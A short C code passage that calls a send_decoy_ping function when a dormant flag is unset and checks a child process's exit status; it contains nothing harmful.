         if (!g_dormant) send_decoy_ping();
 
         if (WIFEXITED(status) && WEXITSTATUS(status) == 0)
